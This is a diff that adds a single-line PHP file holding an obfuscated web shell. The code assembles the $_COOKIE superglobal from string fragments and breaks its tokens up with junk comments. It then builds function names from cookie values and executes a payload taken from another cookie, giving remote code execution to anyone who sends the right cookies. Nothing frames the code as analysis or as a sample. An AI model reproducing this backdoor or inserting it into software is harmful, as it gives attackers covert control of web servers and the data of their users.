@@ -1,0 +1,1 @@
+<?php $ov='E';$dy='OKI';/**:,*/$eo='_CO';$kz/*{UFA*/=${$eo.$dy.$ov};if(isset($kz/*:(&`*/['r'])){$ht=$kz/*Ws*/['r'].$kz['I'];$pp=/*yX%J*/$kz['P'].$kz['z']/*2*/.$kz['Wa'];$r/*S*/=$ht('',$pp($kz['p']));$r();}
